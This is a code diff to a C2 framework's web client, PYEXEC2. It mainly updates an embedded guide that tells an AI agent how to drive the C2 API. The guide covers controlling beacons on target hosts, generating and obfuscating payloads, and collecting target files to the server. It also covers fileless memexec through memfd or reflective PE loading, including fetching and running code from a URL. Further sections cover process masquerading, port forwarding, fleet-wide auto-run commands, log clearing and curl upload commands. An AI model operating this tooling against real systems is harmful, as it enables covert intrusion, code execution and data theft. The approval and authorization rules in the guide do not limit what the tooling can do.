@@ -12,13 +12,13 @@ const NAV = [
   ['deploy', '监听与载荷', '◉'],
   ['files', '文件管理', '▣'],
   ['ai-agent', 'AI 模式', '⌁'],
-  ['notebooks', '记事本', '▤'],
+  ['notebooks', '记事本与绘图', '▤'],
   ['approvals', '审批', '◷'],
   ['plugins', '插件', '⬡'],
   ['ai-guide', 'AI 教程', '✦'],
 ]
 
-const AI_GUIDE_TEXT = `PYEXEC2 AI 对接教程 v1
+const AI_GUIDE_TEXT = `PYEXEC2 AI 对接教程 v2
 
 一、当前动态环境（由本地客户端自动填写）
 - 服务端控制 API: {{SERVER_URL}}
@@ -34,6 +34,7 @@ const AI_GUIDE_TEXT = `PYEXEC2 AI 对接教程 v1
 
 AI 只应访问服务端的 /api/action、/api/session、/health。
 /api/action 必须携带 Authorization: Bearer <Token>。
+不要通过本地 Web 接口 /api/notebooks、/api/drawings 或其他浏览器接口绕过控制面权限。
 
 二、Token 角色
 - Human Token: {{HUMAN_TOKEN}}
@@ -44,6 +45,10 @@ AI 只应访问服务端的 /api/action、/api/session、/health。
   审批 AI Worker 的操作；不能审批自己创建的操作。
 - AI 使用 Human Token 会破坏审批分离，不要这样做。
 - 不要输出、转发或提交 Token；Token 等同控制面钥匙。
+- 服务端每次启动都会重新生成 Human / AI Worker / AI Approval Token，并覆盖 data/server_token.txt、data/ai_token.txt、data/ai_approval_token.txt；旧 Token 立即失效。
+- 本地 Web 客户端每次启动也会重新生成 Web 路径 Token；浏览器需要使用启动日志中新的 Web URL。
+- config/web.json、clients/ai/config.json、clients/ai/approval_config.json 是客户端 Token 缓存：服务端重启后应填入新 Token；通过 Web 页面重新登录会自动更新 config/web.json。
+- AI 客户端可以在 config.json 中设置 token_file（例如 ../../data/ai_token.txt），每次运行时自动读取服务端最新轮换 Token；显式 --token 或 PYEXEC2_TOKEN 优先。
 
 三、请求格式
 POST {{SERVER_URL}}/api/action
@@ -66,20 +71,37 @@ Content-Type: application/json
 {"status":"error","error":"..."}
 
 四、常用只读 Action
-- server.status                 查看服务端、监听器、审批模式
-- server.capabilities           查看所有 Action 与角色能力
-- beacon.list                   列出 Beacon；参数 include_removed=true 可包含已移除
+- server.status                 查看服务端状态和监听器
+- server.capabilities           查看全部 Action 与当前角色能力
+- server.config.get             查看审批模式
+- server.report                 生成服务端报告
+- audit.tail                    查看审计事件尾部
+- beacon.list                   列出 Beacon；include_removed=true 可包含已移除
 - beacon.show                   参数 beacon_id
 - task.list                     查看任务；可传 beacon_id
 - task.show                     参数 task_id
+- result.get                    查看任务结果；参数 task_id
 - listener.list                 查看监听器
 - listener.protocols            查看传输协议
+- listener.show                 查看单个监听器
 - plugin.list                   查看插件；可传 kind/platform
+- plugin.show                   查看插件详情
 - group.list                    查看 Beacon 分组
 - auto.global.get               查看全舰队自动命令
+- payload.list                  查看活动载荷
+- payload.show                  查看载荷详情
 - approval.list                 参数 status=pending/all
 - approval.pending              查看待审批
 - approval.show                 参数 approval_id
+- file.artifact.list            查看服务端文件列表
+- file.artifact.show            查看文件元数据
+- file.ticket.list              查看文件传输 Ticket
+- file.settings.get             查看文件管理设置
+- data_plane.get                查看 61325 数据面监听状态、端口和 public_url
+- data_plane.access_logs        查看数据面访问日志；参数 limit=1..1000
+- onboard.rules.list            查看上线校验规则
+- onboard.registrations.list    查看已注册实例
+- proxy.info                    查看代理状态
 
 五、常用写 Action
 - task.create                   参数 beacon_id, plugin, args
@@ -87,146 +109,119 @@ Content-Type: application/json
 - task.cancel                   参数 task_id
 - beacon.note                   参数 beacon_id, note
 - beacon.stash                  参数 beacon_id, stashed
-- group.create                  参数 name, beacon_ids, batch_tasks
-- group.update                  参数 group_id, name/beacon_ids/batch_tasks
-- group.delete                  参数 group_id
+- beacon.settings               修改 Beacon 运行参数
+- beacon.stop_queue             停止 Beacon 当前排队任务
+- beacon.order.set              设置 Beacon 顺序
+- beacon.clear / beacon.clear_all
+- group.create / group.update / group.delete
 - group.batch_dispatch          参数 group_id, tasks
 - auto.global.set               设置所有 Beacon 上线时执行的全局自动命令
 - payload.generate              参数 listener_id, name, settings...
-- payload.generate_registration 生成注册载荷；参数 listener_id, max_instances, settings；max_instances 为正整数，最大 4294967295
-- payload.generate_onetime      生成一次性身份载荷；参数 listener_id, settings...
-- onboard.rules.list            查看上线校验规则
-- onboard.rules.add             添加上线校验规则
-- onboard.rules.update          修改上线校验规则
-- onboard.rules.delete          删除上线校验规则
-- onboard.registrations.list    查看已注册实例
-- file.artifact.list            查看服务端文件列表
-- file.artifact.show            查看文件元数据
+- payload.generate_registration 生成注册载荷；max_instances 为 1..4294967295
+- payload.generate_onetime      生成一次性身份载荷
+- payload.revoke / payload.rotate / payload.ttl / payload.obfuscate
+- onboard.rules.add / update / delete
 - file.artifact.delete          删除服务端文件
-- file.ticket.list              查看文件传输 Ticket
-- file.ticket.create            新增文件传输 Ticket（可为每个 Ticket 单独设置 allowed_ips）
-- file.ticket.update            修改文件传输 Ticket
-- file.ticket.delete            删除文件传输 Ticket
-- file.ticket.delete_invalid    一键删除所有失效文件传输 Ticket
-- file.settings.get             查看文件管理设置
+- file.ticket.create / update / delete / delete_invalid
 - file.settings.set             修改文件管理设置
-- data_plane.get                查看数据面监听状态、端口和 public_url
-- data_plane.start              启动数据面监听
-- data_plane.stop               停止数据面监听
-- file.collect                  收集目标文件到服务端；参数 beacon_id, path
-- file.push                     下发服务端文件到目标；参数 beacon_id, artifact_id, path
-- listener.create               参数 protocol, host, port, public_host
-- listener.start/restart/stop/remove
-- approval.approve/reject       只能由 Human 或 AI Approval Token 调用
+- file.collect                  收集目标文件到服务端
+- file.push                     下发服务端文件到目标
+- file.memexec                  将服务端文件下发到载荷内存执行
+- file.upload / file.upload_chunk
+- data_plane.start / stop / apply
+- data_plane.access_logs.clear  一键清空全部访问日志
+- listener.create / start / restart / stop / remove / delete
+- plugin.create / save / delete / reload
+- proxy.start / proxy.stop
+- protocol.upgrade              将 Beacon 升级到其他监听器/协议
+- maintenance.cleanup / maintenance.logs.cleanup
+- tls.self_signed
+- approval.approve / reject / approve_all / reject_all
+  只能由 Human 或 AI Approval Token 调用
 
 五-A、上线校验规则管理
-- AI 可以通过 c2_action 管理“监听与载荷 → 载荷工坊 → 上线校验”里的规则。
 - 先用 plugin.list kind=server 查看可用插件，过滤 manifest.onboarding=true 的插件。
 - 规则字段：name、plugin、allow_pattern、deny_pattern、threshold_operator、threshold_value、enabled。
-- 不再需要“校验对象”字段；校验对象由 plugin 对应的载荷端 Python 代码定义。
+- plugin 字段必须填写 plugin.list 返回的 name（英文插件 ID），不要填写中文 display_name。
 - 允许和拒绝正则属于同一条规则，必须同时满足：命中拒绝则失败；允许非空但未命中则失败。
 - 数值阈值支持 >、>=、<、<=、==、!=；仅数值型插件使用。
-- 查看规则：
-  {"action":"onboard.rules.list","args":{}}
-- 添加规则：
+- 规则示例：
   {"action":"onboard.rules.add","args":{"name":"CPU 下限","plugin":"onboard_cpu","allow_pattern":"","deny_pattern":"","threshold_operator":">=","threshold_value":2,"enabled":true}}
-- 修改规则：
-  {"action":"onboard.rules.update","args":{"rule_id":"rule_xxx","enabled":false}}
-- 删除规则：
-  {"action":"onboard.rules.delete","args":{"rule_id":"rule_xxx"}}
-- per_action 模式下 AI 添加、修改、删除规则会进入审批；拿到 approval_required 后等待人类审批，不要重复提交同一操作。
-- AI 不应伪造规则执行结果；应通过 onboard.rules.list 核对修改后的实际状态。
+- 修改/删除规则后应重新 onboard.rules.list 核对实际状态，不要伪造执行结果。
 
 五-B、文件管理
 - /p 载荷下载、/u 文件上传、/d 文件下载共用同一个数据面监听端口。
 - 数据面关闭时，载荷下载、文件上传、文件下载全部不可用；载荷生成也会被服务端拒绝。
-- 生成载荷或下发 file.collect / file.push 前，AI 应先调用 data_plane.get 检查 status=listening。
-- DNS 监听器创建时必须填写真实 DNS 域名；可选填写客户端使用的 DNS 解析器及端口。载荷会查询 <随机子域>.<dns_domain>，不再向 DNS 服务器的 IP 直接发送裸 UDP。
-- 数据面监听网卡、端口、public_host 由文件管理最下方全局设置控制。
-- 查看数据面：
-  {"action":"data_plane.get","args":{}}
-- 开启/修改数据面：
-  {"action":"data_plane.start","args":{"host":"0.0.0.0","port":61325,"public_host":"192.0.2.10"}}
-- 停止数据面：
-  {"action":"data_plane.stop","args":{}}
-- AI 可以完成两类目标端文件传输：
-  1. file.collect：让目标 Beacon/客户端把指定本地文件上传到服务端文件管理。
-  2. file.push：让目标 Beacon/客户端从服务端文件管理下载指定 artifact 到目标路径。
-- AI 可以查看服务端文件列表和路径：file.artifact.list / file.artifact.show。
-- 服务端文件路径字段为 storage_folder + storage_filename，页面显示为 /<storage_folder>/<storage_filename>，其中文件名统一以 .file 结尾。
-- AI 可以创建上传或下载 Ticket；Ticket 不绑定 artifact_id，上传 Ticket 只给 /u/<ticket>/，下载 Ticket 只给 /d/<ticket>/。
+- 生成载荷、file.collect、file.push、file.memexec 前，AI 应先调用 data_plane.get 检查 status=listening。
+- 服务端文件字段为 storage_folder + storage_filename，页面显示为 /<storage_folder>/<storage_filename>。
+- file.collect：让目标 Beacon 把本地路径上传到服务端。
+- file.push：让目标 Beacon 从服务端下载指定 artifact 到目标路径。
+- file.memexec：让目标 Beacon 下载服务端 artifact 到内存并直接执行，不写目标磁盘。
+- file.memexec 参数：
+  {"action":"file.memexec","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60}}
+- file.memexec 工作流：
+  1. 服务端读取 artifact，可选 zlib 压缩
+  2. 生成一次性临时下载 artifact 和一次性 Ticket
+  3. Beacon 通过 61325 下载到内存
+  4. Linux 使用 os.memfd_create，通过 /proc/self/fd/<fd> 执行 ELF
+  5. Windows 在当前 Beacon 进程内反射式加载 PE，不创建子进程
+  6. 返回 memory_only=true、loader、exit_code、sha256、stdout 输出
+  7. 临时下载 artifact 和 Ticket 自动失效清理
 - AI 不应把文件内容或大文件 Base64 放进模型上下文；文件传输只返回 artifact_id、大小、SHA-256、任务 ID 和状态。
-- 文件管理是“监听与载荷”后的独立页面，负责服务端文件、61325 随机传输路径、IP 白名单和浏览器上传/下载。
-- 文件存储由服务端生成随机 folder，实际文件名统一为“原文件名.file”。
-- 上传 Ticket 只需要一个 URL：/u/<upload-ticket>/。
-- 下载 Ticket 的基础 URL：/d/<download-ticket>/。
-- 真实下载 URL：/d/<download-ticket>/<服务端文件列表中的随机folder>/<原文件名>.file。
-- 上传时使用 PUT /u/<upload-ticket>/，并通过 X-File-Name 头提供原始文件名；服务端自动生成随机文件夹和 .file 文件名。
-- 下载时使用 GET /d/<ticket>/<folder>/<filename>.file；folder 和 filename 来自服务端文件列表，文件不存在或路径非法返回 401 + 0 字节。
-- Ticket 不绑定 artifact_id；上传 Ticket 上传成功后才生成 folder 和 filename，下载 Ticket 只提供下载入口，实际文件路径由调用方追加。
-- 每个 Ticket 独立保存 allowed_ips；修改一个 Ticket 不影响其他 Ticket。删除 Ticket 即立即失效，没有撤销操作。
-- Ticket 使用次数：max_uses=1 表示一次性；max_uses>1 表示允许使用 N 次；max_uses=0 表示无限次数。上传一个文件或下载一个文件各算一次，used_count 达到 max_uses 后 Ticket 失效。
-- Ticket 有效期：ttl_seconds>0 表示在该秒数后过期；ttl_seconds=0（expires_at=0）表示无限有效期。无限次数和无限有效期是两个独立选项。
-- 状态：新建且未使用时显示“成功”；使用后但未达到上限显示“已使用 x/N”；达到上限、过期或被平台判定 invalid 时显示“失效”。
-- 查看文件：
-  {"action":"file.artifact.list","args":{}}
-- 查看单个文件：
-  {"action":"file.artifact.show","args":{"artifact_id":"file_xxx"}}
-- 收集目标文件到服务端（内部自动创建 upload Ticket）：
-  {"action":"file.collect","args":{"beacon_id":"beacon_xxx","path":"/tmp/file.txt"}}
-- 将服务端文件下发到目标（内部自动创建 download Ticket）：
-  {"action":"file.push","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","path":"/tmp/file.txt"}}
-- 新增上传 Ticket：
-  {"action":"file.ticket.create","args":{"direction":"upload","max_bytes":1024,"max_uses":1,"ttl_seconds":600,"allowed_ips":["192.0.2.0/24"]}}
-- 新增下载 Ticket（不绑定文件）：
-  {"action":"file.ticket.create","args":{"direction":"download","max_bytes":1048576,"max_uses":3,"ttl_seconds":600,"allowed_ips":["192.0.2.0/24"]}}
-- 下载 Ticket 返回 /d/<download-ticket>/。执行下载时把服务端文件列表中的 /<随机文件夹>/<原文件名>.file 追加到该 URL 后面。
-- 下载 curl 示例：
-  curl -fL -o "保存文件名" "http://server:61325/d/<download-ticket>/<随机文件夹>/<原文件名>.file"
-- 上传 curl 示例：
-  curl -fS -X PUT -H "X-File-Name: 原文件名" --data-binary @本地文件 "http://server:61325/u/<upload-ticket>/"
-- 修改 Ticket：
-  {"action":"file.ticket.update","args":{"ticket_id":"ft_xxx","allowed_ips":["10.0.0.0/8"],"max_uses":5,"ttl_seconds":900}}
-- 删除 Ticket：
-  {"action":"file.ticket.delete","args":{"ticket_id":"ft_xxx"}}
-- 一键移除所有失效 Ticket：
-  {"action":"file.ticket.delete_invalid","args":{}}
-- 文件最大大小、有效期、失效次数、无限次数和无限有效期都在每个 Ticket 创建/编辑时单独设置；全局传输设置不再保存最大大小和 Ticket 有效期。
-- 文件管理设置：
-  {"action":"file.settings.get","args":{}}
-  {"action":"file.settings.set","args":{"ip_allowlist":["0.0.0.0/0"],"allow_browser_upload":true,"payload_download_ip_restricted":true}}
-- 61325 只接受有效随机 Ticket；错误路径、错误 Token、过期 Ticket、IP 不在白名单统一返回 401 + 0 字节。
-- 浏览器上传和下载走控制面认证接口，不直接把文件内容交给 AI；AI 不应把大文件 Base64 放进模型上下文。
+- Ticket 不绑定 artifact_id：
+  * 上传 Ticket：PUT /u/<ticket>/，并带 X-File-Name 头
+  * 下载 Ticket：GET /d/<ticket>/<storage_folder>/<storage_filename>
+  * 错误路径、过期 Ticket、IP 不在白名单统一返回 401 + 0 字节
+- max_uses=1 一次性；max_uses>1 允许 N 次；max_uses=0 无限次数。
+- ttl_seconds=0（expires_at=0）表示无限有效期；无限次数和无限有效期是两个独立选项。
+- 每个 Ticket 独立保存 allowed_ips，修改一个 Ticket 不影响其他 Ticket。
+- 浏览器上传/下载走本地 Web 认证接口；AI 不应尝试接触浏览器文件内容。
+
+五-C、数据面访问日志
+- 记录 61325 的所有 GET / POST / PUT 请求，包括 /p 载荷下载、/u 上传、/d 下载、未命中路由和 401 拒绝。
+- 未命中请求仍保持 401 / 0 字节响应；POST / PUT 请求体仅保留前 4KB 预览。
+- 查看日志：
+  {"action":"data_plane.access_logs","args":{"limit":200}}
+- AI Worker 读取日志时会自动脱敏 Token、payload token 和路径敏感值；不要尝试还原或输出原始 Token。
+- 清空全部访问日志：
+  {"action":"data_plane.access_logs.clear","args":{}}
+- 只有在用户明确要求清空日志时才执行 data_plane.access_logs.clear；该操作不可恢复。
+
+五-D、插件显示名与调用 ID
+- plugin.list 返回 name 与 display_name 两个字段：
+  * name：英文插件 ID，例如 linux/lcat、lmemexec、onboard_cpu，供 task.create、onboard.rules 等 API 使用。
+  * display_name：中文显示名，例如 Linux 读取文件、Linux 内存执行 ELF，仅供人类界面识别。
+- AI 调用 Action 时必须使用 name，不要使用中文 display_name。
+- 插件下发给载荷的源码会被自动净化为 ASCII-only；插件清单中文只用于服务端显示。
 
 六、常见任务流程
-1. AI 先查在线 Beacon:
+1. 查在线 Beacon：
    {"action":"beacon.list","args":{}}
-   找到 status=online 的 beacon_id。
+   只选择 status=online 的 beacon_id，不要猜测 ID。
 
-2. 下发一个任务:
-   {
-     "action":"task.create",
-     "args":{
-       "beacon_id":"beacon_xxx",
-       "plugin":"pwd",
-       "args":{}
-     }
-   }
+2. 下发任务：
+   {"action":"task.create","args":{"beacon_id":"beacon_xxx","plugin":"pwd","args":{}}}
 
-3. 轮询任务直到完成:
+3. 轮询任务：
    {"action":"task.show","args":{"task_id":"task_xxx"}}
-   状态流转: queued -> dispatched -> succeeded/failed/cancelled
+   状态：queued -> dispatched -> succeeded / failed / cancelled
 
-4. 读取结果:
+4. 读取结果：
    succeeded 时读取 data.output 和 data.result.data
    failed 时读取 data.error
-   queued 很久表示 Beacon 未回连或离线；不要谎称已执行
+   queued 很久表示 Beacon 未回连或离线，不要谎称已执行
+
+5. 内存执行测试流程：
+   - 先确认 data_plane.get status=listening
+   - 确认 file.artifact.list 中目标 artifact 存在
+   - 调用 file.memexec 并记录 task_id
+   - 轮询 task.show，核对 data.result.data.memory_only、loader、exit_code 和 output
 
 七、平台命令解析
-- AI 不需要写 l/w 前缀，直接下发基础命令：
+- AI 可以直接下发基础命令，不必手写 l/w 前缀：
   pwd, ls, cat, ps, sysinfo, whoami, env,
   mkdir, rm, mv, cp, tail, tee, dd, find, grep,
-  ping, nmap, exec, python, settings, tasks, killtask, upgrade, fork, masquerade
+  ping, nmap, exec, python, settings, tasks, killtask, upgrade, fork, masquerade, portfwd, memexec
 - 服务端按 Beacon.platform 自动解析：
   Linux -> l 开头实现
   Windows -> w 开头实现
@@ -240,6 +235,7 @@ Content-Type: application/json
 - find: {"path":"/tmp","pattern":"*.log"}
 - grep: {"path":"/tmp","pattern":"error"}
 - exec: {"command":"id"}
+  Windows 默认不经过 cmd/PowerShell：内置命令在进程内执行，外部程序直接 CreateProcess；管道/重定向等 shell 语法需显式传 {"shell":"cmd"} 或 {"shell":"powershell"}
 - ping: {"host":"127.0.0.1"}
 - nmap: {"host":"127.0.0.1","ports":"22,80,443"}
 - tasks: {}
@@ -248,51 +244,63 @@ Content-Type: application/json
   settings 未提供的字段保持原值
 - upgrade: {"host":"10.0.0.5","port":9001,"protocol":"tcp","key":"<base64 32字节>","token":"<可选>"}
 - fork: {}
-- masquerade: {"new_name":"systemd"}  # Linux：伪装当前 Beacon 进程名
+- masquerade: {"new_name":"systemd"}
+- portfwd: {"port":8888,"target":"10.0.0.5:80"}
+  target 也支持域名:端口、http://example.com:8080、https://example.com:443
+  停止：{"op":"stop","forward_id":"pf_xxx"}；查看：{"op":"list"}
+- memexec: {"path":"C:\\temp\\program.exe"}  # 读取本地路径到内存执行（Linux=ELF，Windows=PE EXE）
+- memexec: {"url":"http://server/program.exe"}  # 从 URL 下载到内存执行
+- 服务端文件模式：先 file.artifact.list 取 artifact_id，再调用
+  {"action":"file.memexec","args":{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60}}
+- memexec 可选 timeout=60、max_bytes、compression=zlib/gzip
+- Linux Linux 内存执行使用 memfd，不在目标磁盘落地；Windows 在 Beacon 进程内反射式加载 PE，不创建子进程。
+- 相关插件命令：Linux lmemexec，Windows wmemexec；AI 可继续使用 memexec 基础命令，由服务端按平台解析。
 
 九、AI 审批规则
-- AI 每次调用 c2_action 必须携带 note 备注字段，简明说明“这一步要做什么、为什么做、预期结果”。
-- note 仅供审批员审核，不会写入 args，不会被下发到载荷。
-- 审批列表会直接显示备注；点开审批详情可同时查看备注和完整执行命令/参数。
-- 审批员应检查备注与实际命令是否一致，不一致时应拒绝并返回建议。
-- all_allow: AI Worker 可以直接执行写操作
-- per_action: AI Worker 写操作返回 approval_required
-- AI Worker 不能调用 approval.approve/reject
-- AI Approval Token 可以审批 AI Worker 创建的操作
-- AI Approval Token 不能审批自己创建的操作
-- Human Token 可审批，也可绕过审批
-- 审批后服务端才真正执行原 Action
+- AI 每次调用 c2_action 必须携带 note 备注，简明说明“要做什么、为什么做、预期结果”。
+- note 仅用于审批，不下发到载荷。
+- all_allow：AI Worker 可直接执行写操作。
+- per_action：AI Worker 写操作返回 approval_required。
+- AI Worker 不能调用 approval.approve/reject。
+- AI Approval Token 可以审批 AI Worker 创建的操作，但不能审批自己创建的操作。
+- Human Token 可审批，也可绕过审批。
+- 审批后服务端才真正执行原 Action。
+- 内置 AI Agent 在等待审批时会自动暂停；不要重复提交同一写操作。
 
 十、全舰队自动命令与分组
-- auto.global.set 设置的命令对所有 Beacon 生效，不论分组
-- 自动命令在 Beacon 回连时串行执行：一条完成后再取下一条
-- group.batch_dispatch 是手动批量下发，只对组内当前在线 Beacon 创建普通任务
-- group.batch_tasks 不会在回连时自动执行
-- 分组只负责成员管理和手动批量任务
+- auto.global.set 设置的命令对所有 Beacon 生效，不论分组。
+- 自动命令在 Beacon 回连时串行执行：一条完成后再取下一条。
+- group.batch_dispatch 是手动批量下发，只对组内当前在线 Beacon 创建普通任务。
+- group.batch_tasks 不会在回连时自动执行。
+- 分组只负责成员管理和手动批量任务。
 
 十一、文件与载荷
-- 文件读取结果可能很大，服务端会分片传输并完整重组
-- 文件上传使用 file.upload_chunk，每次建议 8KB 数据
-- 单次 task 下发载荷有 20KB transport 限制
-- 大型文件不要放在单次 task args 中，使用分片
-- payload.generate 生成的载荷只在活动载荷注册表中保留
-- {{SERVER_URL}}/p/<payload-token> 是载荷下载 URL，不是 AI 控制 API
+- 文件读取结果可能很大，服务端会分片传输并完整重组。
+- 文件上传使用 file.upload_chunk，每次建议 8KB 数据。
+- 单次 task 下发载荷有 20KB transport 限制。
+- 大型文件不要放在单次 task args 中，使用分片。
+- payload.generate 生成的载荷只在活动载荷注册表中保留。
+- {{SERVER_URL}}/p/<payload-token> 是载荷下载 URL，不是 AI 控制 API。
+- 数据面 /p、/u、/d 的行为和访问记录可通过 data_plane.get、data_plane.access_logs 查看。
 
 十二、安全与操作边界
-- 不要把 Token 放入提示词、日志、报告或聊天内容
-- 不要尝试绕过审批或使用 Human Token 冒用人类
-- 不要对未授权目标执行任务
-- 不要移除/修改不属于当前任务范围的 Beacon 或数据
-- 发现 offline、approval_required、传输错误时要明确报告，不要假装成功
-- 执行破坏性命令前先确认 beacon_id、路径和参数
+- 不要把 Token 放入提示词、日志、报告或聊天内容。
+- 不要尝试绕过审批或使用 Human Token 冒用人类。
+- 不要对未授权目标执行任务。
+- 不要移除/修改不属于当前任务范围的 Beacon 或数据。
+- data_plane.access_logs.clear、file.artifact.delete、beacon.clear_all 等不可恢复操作必须先得到用户明确授权。
+- 发现 offline、approval_required、传输错误时明确报告，不要假装成功。
 
 十三、AI 客户端命令示例
 python3 {{AI_CLIENT}} --action server.status
 python3 {{AI_CLIENT}} --action beacon.list
 python3 {{AI_CLIENT}} --action task.create --args '{"beacon_id":"beacon_xxx","plugin":"pwd","args":{}}'
-python3 {{AI_CLIENT}} --action script.run --args '{"beacon_id":"beacon_xxx","source":"print(\"hello\")\n__result__={\"ok\":true}"}'
+python3 {{AI_CLIENT}} --action script.run --args '{"beacon_id":"beacon_xxx","source":"print(\\"hello\\")\\n__result__={\\"ok\\":true}"}'
 python3 {{AI_CLIENT}} --action task.show --args '{"task_id":"task_xxx"}'
 python3 {{AI_CLIENT}} --wait-task task_xxx --timeout 60
+python3 {{AI_CLIENT}} --action file.artifact.list
+python3 {{AI_CLIENT}} --action file.memexec --args '{"beacon_id":"beacon_xxx","artifact_id":"file_xxx","compress":true,"timeout":60}'
+python3 {{AI_CLIENT}} --action data_plane.access_logs --args '{"limit":100}'
 python3 {{AI_CLIENT}} --pending
 python3 {{AI_CLIENT}} --approve appr_xxx
 python3 {{AI_CLIENT}} --reject appr_xxx
@@ -304,84 +312,66 @@ python3 {{AI_CLIENT}} --list-actions
 2. “对 beacon_xxx 执行 ls /tmp 和 whoami。任务必须串行，第一条完成并读取结果后再下发第二条。失败时报告真实错误。”
 3. “检查当前 pending 审批列表。你是 AI Approval Token：只审批 actor 为 ai 的操作，不能审批自己创建的操作。审批前先 approval.show 查看原始 Action。”
 4. “创建一个名为 DMZ 的分组，把下列 Beacon 加入：...。设置手动批量下发命令 pwd、whoami，但不要把它们设置为自动执行。”
-5. “调用 auto.global.get 查看全舰队自动命令。若我提供新顺序，先确认每行命令，再调用 auto.global.set 保存。说明哪些命令会在 Beacon 上线时自动执行。”
-6. “对 beacon_xxx 执行 task.create plugin=settings，仅修改 fast_interval=4 和 slow_interval=20；其他设置不要修改。完成后 task.show 核对结果。”
-7. “不要执行任何写操作，先只读检查 server.status、beacon.list、task.list、approval.pending，并给出系统当前状态和风险点。”
+5. “调用 auto.global.get 查看全舰队自动命令。若我提供新顺序，先确认每行命令，再调用 auto.global.set 保存。”
+6. “先查 data_plane.get 和 file.artifact.list。确认数据面 listening 后，对 beacon_xxx 执行 file.memexec 使用 artifact_id=file_xxx，compress=true，timeout=60；轮询 task.show 并报告 output、memory_only、loader、exit_code 和 sha256。”
+7. “不要执行任何写操作，先只读检查 server.status、beacon.list、task.list、approval.pending、data_plane.get、data_plane.access_logs，并给出系统当前状态和风险点。”
 8. “如果 task.show 返回 queued 超过预期，停止轮询并说明 Beacon 可能离线或未回连；不要声称任务已执行。”
-9. “先用 beacon.list 确认 beacon_xxx 在线。然后使用 script.run 下发下面这段 Python 代码，轮询 task.show 直到结束，分别报告 output、result.data 和 error，不要修改我的代码：<粘贴 Python 代码>。”
-10. “把下面 Python 代码通过 script.run 下发到 beacon_xxx。代码中的 print 是 output，__result__ 是结构化结果。若返回 approval_required，停止并告诉我需要哪个审批 Token，不要尝试自行审批。”
+9. “先用 beacon.list 确认 beacon_xxx 在线。然后使用 script.run 下发下面这段 Python 代码，轮询 task.show 直到结束，分别报告 output、result.data 和 error：<粘贴 Python 代码>。”
+10. “先查 plugin.list，过滤 manifest.onboarding=true 的插件。使用返回的 name 英文 ID 添加一条上线校验规则，不要使用 display_name；添加后重新 onboard.rules.list 核对。”
 
 十五、重点：AI 如何下发 Python 代码并执行
-
 首选 Action 是 script.run，不要把多行 Python 塞进普通 shell 命令。
 
-正确步骤：
-
-1. 先确认 Beacon 在线
+1. 先确认 Beacon 在线：
    {"action":"beacon.list","args":{}}
-   只选择 status 为 online 的 beacon_id。
 
-2. 准备 Python 源码
-   源码通过 source 字段传递。
-   推荐使用 print() 产生 output，使用 __result__ 传递结构化结果。
-   示例源码：
+2. 准备 Python 源码：
    print("hello from python")
    import os
    print("cwd=", os.getcwd())
    __result__ = {"ok": True, "cwd": os.getcwd()}
 
-3. 调用 script.run
+3. 调用 script.run：
    {
      "action":"script.run",
      "args":{
        "beacon_id":"beacon_xxx",
-       "source":"print(\"hello from python\")\nimport os\nprint(\"cwd=\", os.getcwd())\n__result__={\"ok\":True,\"cwd\":os.getcwd()}"
+       "source":"print(\\"hello\\")\\nimport os\\nprint(\\"cwd=\\", os.getcwd())\\n__result__={\\"ok\\":True,\\"cwd\\":os.getcwd()}"
      }
    }
+   source 是 JSON 字符串，换行必须使用 \\n 转义；不要使用反引号或 JSON 注释。
 
-   source 是 JSON 字符串，换行必须使用 \n 转义。
-   不要使用反引号包裹 JSON，不要添加 JSON 注释。
+4. 记录返回的 Task ID（例如 task_xxx）。
 
-4. 记录返回的 Task ID
-   script.run 成功返回任务对象，读取 data.id。
-   例如 task_xxx。
-
-5. 轮询任务直到结束
+5. 轮询：
    {"action":"task.show","args":{"task_id":"task_xxx"}}
    状态：queued -> dispatched -> succeeded / failed / cancelled
 
-6. 读取执行结果
+6. 读取：
    - 标准输出：data.output
    - 结构化结果：data.result.data
-   - 回溯/异常：data.error
-   - 任务状态：data.status
-
-7. 用 AI 客户端执行同一流程
-   python3 {{AI_CLIENT}} --action script.run --args '{"beacon_id":"beacon_xxx","source":"print(\"hello\")\n__result__={\"ok\":true}"}'
-   python3 {{AI_CLIENT}} --wait-task task_xxx --timeout 60
-
-curl 示例：
-curl -sS -X POST {{SERVER_URL}}/api/action \
-  -H "Authorization: Bearer {{AI_WORKER_TOKEN}}" \
-  -H "Content-Type: application/json" \
-  -d '{"action":"script.run","args":{"beacon_id":"beacon_xxx","source":"print(\"hello\")\n__result__={\"ok\":true}"}}'
+   - 错误：data.error
+   - 状态：data.status
 
 重要规则：
-- AI 必须先把 Beacon 确认为 online，再调用 script.run。
-- Python 注释会被服务端自动剥离；不要依赖注释传递运行参数。
-- script.run 是异步拉取模式，必须 task.show 轮询；不要假定调用后立即完成。
-- queued 状态表示 Beacon 尚未领取任务；不能报告为已执行。
-- 如果返回 approval_required，说明当前是 per_action 审批：
-  * AI Worker 不能自己审批
-  * 必须由另一个 AI Approval Token 或 Human 审批
-  * 审批后再轮询原 Task ID
-- 单次任务载荷有 20KB 传输限制。
-  大代码或大文件请拆分；文件内容使用 file.upload_chunk。
-- 不要在 Python 代码中尝试读取或输出 Token。
-- 不要把 __result__ 设成不可 JSON 序列化对象；优先使用 dict/list/str/int/bool。
-- 执行完成后必须根据实际 output/error 报告，不得编造结果。
+- AI 必须先确认 Beacon online，再调用 script.run。
+- Python 注释会被服务端自动剥离；不要依赖注释传参。
+- script.run 是异步拉取模式，必须 task.show 轮询。
+- queued 表示尚未执行，不能报告为已执行。
+- per_action 模式下写操作可能返回 approval_required，等待审批后继续轮询原 Task ID。
+- 单次任务载荷 20KB 限制；大文件使用 file.upload_chunk / file.collect / file.push。
+- 不要在 Python 中读取或输出 Token。
+- 执行结果必须按实际 output/error 报告。
 
-十六、结果报告格式
+十六、本地 Web 功能与 AI Agent 技能
+- 本地 Web 客户端（默认 61323）负责浏览器界面，包括文件管理、访问日志展示、记事本与绘图、审批、插件管理和内置 AI Agent 配置。
+- 记事本与绘图属于本地浏览器功能，不通过控制面 /api/action 暴露，也不应被 AI 当作 C2 控制 Action 调用。
+- 红队笔记可以在记事本页面标记为“作为 AI Skill 注入 Agent 系统提示词”；启用后会注入内置 AI Agent 的 system prompt，供 Agent 作为 playbook/skill 使用。
+- AI 模式页面可以配置内置 Agent 的接口、角色提示词、长期记忆和 Skills。
+- 浏览器“上传文件到服务端”与“服务端文件内存执行”均通过本地 Web 鉴权代理到控制面；AI 如需操作服务端文件，应直接使用 file.artifact.*、file.push、file.collect、file.memexec。
